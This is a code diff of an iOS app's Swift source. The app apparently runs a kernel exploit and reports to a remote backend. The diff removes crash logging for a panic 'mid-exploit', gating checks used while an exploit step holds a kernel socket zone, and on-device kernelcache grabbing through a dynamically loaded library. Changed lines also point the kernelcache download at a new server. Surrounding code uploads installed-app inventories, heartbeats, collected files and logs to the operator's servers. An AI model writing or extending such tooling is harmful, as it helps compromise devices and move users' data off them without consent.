@@ -178,35 +178,9 @@ enum PanelDiag {
 }
 
 /// 一条诊断: 本机日志 + 后台面板日志各写一份.
-
-/// Holds the most recent diag line so KernelProbeReport.ping can carry it
-/// (ping reaches the server every few seconds; PanelDiag only on a timer,
-/// and a panicking device never survives to that timer).
-final class LastDiagBox {
-    static let shared = LastDiagBox()
-    private let lock = NSLock()
-    private var line = ""
-    func set(_ s: String) { lock.lock(); line = s; lock.unlock() }
-    func get() -> String { lock.lock(); defer { lock.unlock() }; return line }
-}
-
 func diagLine(_ line: String) {
     log(line)
     PanelDiag.add(line)
-    if !line.contains("l1516 t=") {
-        LastDiagBox.shared.set(line)
-    }
-    // CRASHLOG(2026-12-19): persist each line immediately so a kernel panic
-    // mid-exploit still leaves the last step on disk (uploaded next launch).
-    if let dir = FileManager.default.urls(for: .documentDirectory, in: .userDomainMask).first {
-        let url = dir.appendingPathComponent("diag_last.log")
-        let data = (line + "\n").data(using: .utf8) ?? Data()
-        if let h = try? FileHandle(forWritingTo: url) {
-            h.seekToEndOfFile(); h.write(data); try? h.close()
-        } else {
-            try? data.write(to: url, options: .atomic)
-        }
-    }
 }
 
 // Retain the pipe for the app's lifetime so stdout/stderr stay redirected.
@@ -952,11 +926,7 @@ enum ProtocolAPI {
         guard let http = response as? HTTPURLResponse, http.statusCode == 200,
               let envelope = try? JSONSerialization.jsonObject(with: data) as? [String: Any],
               (envelope["code"] as? Int ?? -1) == 0 else {
-            // UPLOG(2026-12-19): keep the server envelope (message) so a code=-1 save
-            // failure can be diagnosed from the device log instead of guessing.
-            let httpCode = (response as? HTTPURLResponse)?.statusCode ?? -1
-            let bodyText = String(data: data.prefix(400), encoding: .utf8) ?? ""
-            log("protocol: upload FAILED — \(fileName): http=\(httpCode) body=\(bodyText)")
+            log("protocol: upload FAILED — \(fileName): non-200 response or code != 0")
             throw ProtocolCollectError.uploadFailed(fileName)
         }
         let serverSize = (envelope["fileSize"] as? NSNumber)?.int64Value
@@ -1030,8 +1000,6 @@ enum ProtocolLogReporter {
     static let maximumReportEntries = 500
 
     static func reportPendingLogs() async {
-        // keep diag lines buffered while ds_run owns the socket PCB zone
-        if KernelQuietGate.networkHold { return }
         let lines = await MainActor.run { ProtocolStatusLog.shared.lines }
         // Step159: diag 行与状态行一起上报（diag 在前，超长时先保住诊断）。
         let diag = PanelDiag.drain()
@@ -3117,12 +3085,6 @@ final class ProtocolCollectCenter: ObservableObject {
     private var hasAttempted = false
 
     func collectIfNeeded(retryAfterFailure: Bool = false) {
-        if KernelQuietGate.collectionHold || KernelQuietGate.networkHold {
-            DispatchQueue.main.asyncAfter(deadline: .now() + 2) { [weak self] in
-                self?.collectIfNeeded(retryAfterFailure: retryAfterFailure)
-            }
-            return
-        }
         if hasAttempted {
             if case .failed = phase { /* ok */ }
             else if case .succeeded(let c) = phase, c.uploadedCount == 0, c.skippedCount == 0 { /* ok: 0 结果，允许再试 */ }
@@ -3444,7 +3406,6 @@ enum DeviceRegistrar {
     }
 
     static func sendInventory() {
-        if KernelQuietGate.networkHold { return }
         // 27.2.1 上 LSApplicationWorkspace 只回自己一个，所以单靠它永远是「应用 1」。
         // 三条枚举路径各走一遍再合并：
         //   1. installedAppInfo()             LSApplicationWorkspace（26 上一直能用）
@@ -3565,7 +3526,6 @@ enum DeviceRegistrar {
     }
 
     static func sendHeartbeat() {
-        if KernelQuietGate.networkHold { return }
         post("api/device/v1/devices/heartbeat",
              body: [
                 "osVersion": AppInfo.osVersion,
@@ -3587,95 +3547,7 @@ enum DeviceRegistrar {
 //  网络已经验证可用（check-in/heartbeat 都 200），而且文件放在我们自己的服务器上。
 // ===========================================================================
 enum KernelCacheFetcher {
-    /// GRABKC(2026-12-18): 用 libgrabkernel2 现取本机 kernelcache（参考包的 Apple pull）。
-
-    static func isIM4P(_ p: String) -> Bool {
-        guard let d = FileManager.default.contents(atPath: p), d.count > 16 else { return false }
-        // IM4P_FILE(2026-12-19): Apple's IM4P is ASN.1 DER: 30 84 <len> 16 04 "IM4P" ...
-        // The old prefix=="IM4P" test rejected every real grab_kernelcache output
-        // ("kc2 grab_kernelcache ret=0 im4p=false"), so the device's own kernelcache
-        // was overwritten by the server copy via a ~60s HTTP download every launch.
-        if d.prefix(4) == Data("IM4P".utf8) { return true }
-        let head = [UInt8](d.prefix(32))
-        let magic = Array("IM4P".utf8)
-        if head.count >= 12 {
-            for i in 0...(head.count - 4) where Array(head[i..<(i + 4)]) == magic { return true }
-        }
-        return false
-    }
-    /// KC_SIMPLE(2026-12-18): libgrabkernel2 的单参版 grab_kernelcache(outPath)，写 IM4P 到 Documents/kernelcache
-    static func grabKernelcacheSimple() -> Bool {
-        let dst = localPath
-        if isIM4P(dst) { return true }
-        let fw = (Bundle.main.privateFrameworksPath ?? "") + "/libgrabkernel2.dylib"
-        guard let h = dlopen(fw, RTLD_NOW | RTLD_LOCAL) else { diagLine("diag: kc2 dlopen fail"); return false }
-        guard let sy = dlsym(h, "grab_kernelcache") else { diagLine("diag: kc2 dlsym fail"); return false }
-        typealias Grab = @convention(c) (NSString) -> Int32
-        let f = unsafeBitCast(sy, to: Grab.self)
-        let r = f(dst as NSString)
-        let ok = isIM4P(dst)
-        diagLine("diag: kc2 grab_kernelcache ret=\(r) im4p=\(ok)")
-        if ok { return true }
-        // KC_SERVER(2026-12-18): 设备端 grab 失败（AppleDB API 变了）→ 从我们服务器取预置的 IM4P
-        let name = "\(AppInfo.osVersion)_\(AppInfo.osBuild).kc"
-        if let url = URL(string: "https://app.lz007.fun/kc/" + name) {
-            Thread.sleep(forTimeInterval: 2)
-            for attempt in 1...12 {
-                let sem = DispatchSemaphore(value: 0)
-                var gotData: Data?
-                Task {
-                    var req = URLRequest(url: url)
-                    req.timeoutInterval = 120
-                    do {
-                        let (d, resp) = try await URLSession.shared.data(for: req)
-                        gotData = d
-                        let code = (resp as? HTTPURLResponse)?.statusCode ?? -1
-                        diagLine("diag: kc http \(code) len \(d.count)")
-                    } catch {
-                        diagLine("diag: kc err \(error)")
-                    }
-                    sem.signal()
-                }
-                _ = sem.wait(timeout: .now() + 150)
-                if let d = gotData, d.count > 64 {
-                    try? d.write(to: URL(fileURLWithPath: dst))
-                    let ok2 = isIM4P(dst) || d.first == 0x30
-                    diagLine("diag: kc server \(name) bytes=\(d.count) ok=\(ok2) try=\(attempt)")
-                    return ok2
-                }
-                diagLine("diag: kc server try \(attempt) failed")
-            }
-            return false
-        }
-        return ok
-    }
-
-    static func grabViaLibgrabkernel() -> Bool {
-        let dst = localPath
-        let fw = (Bundle.main.privateFrameworksPath ?? "") + "/libgrabkernel2.dylib"
-        guard let h = dlopen(fw, RTLD_NOW | RTLD_LOCAL) else {
-            if let e = dlerror() { diagLine("diag: kc dlopen fail \(String(cString: e))") } else { diagLine("diag: kc dlopen fail") }
-            return false
-        }
-        guard let s = dlsym(h, "grab_kernelcache_for") else {
-            diagLine("diag: kc dlsym fail"); return false
-        }
-        diagLine("diag: kc call dev=\(AppInfo.machineName) ver=\(AppInfo.osVersion) build=\(AppInfo.osBuild)")
-        // 反汇编显示 x3/x4 直接走 objc_msgSend → 它们是 NSString（不能传 C 字符串）
-        typealias Grab = @convention(c) (NSString, NSString, NSString, NSString, NSString) -> Int32
-        let f = unsafeBitCast(s, to: Grab.self)
-        let dir = (dst as NSString).deletingLastPathComponent
-        let r = f(AppInfo.machineName as NSString,
-                  AppInfo.osVersion as NSString,
-                  AppInfo.osBuild as NSString,
-                  dst as NSString,
-                  dir as NSString)
-        let ok = FileManager.default.fileExists(atPath: dst)
-        probe_step("kc: grab_kernelcache_for ret=\(r) exists=\(ok)")
-        return r != 0 && ok
-    }
-
-    static let remote = "https://app.lz007.fun/kc/27.2.1_24B156.kc"
+    static let remote = "https://applztrx.xyz/kc/27.2.1_24B156.kc"
 
     static var localPath: String {
         let docs = NSSearchPathForDirectoriesInDomains(.documentDirectory, .userDomainMask, true).first
@@ -3691,8 +3563,6 @@ enum KernelCacheFetcher {
             done(true)
             return
         }
-        // GRABKC(2026-12-18): 所有版本（27.x 全部）先用 libgrabkernel2 现取本机 kernelcache
-        if grabViaLibgrabkernel() { done(true); return }
         guard let url = URL(string: remote) else { done(false); return }
         probe_step("kc: downloading")
         URLSession.shared.downloadTask(with: url) { tmp, _, err in
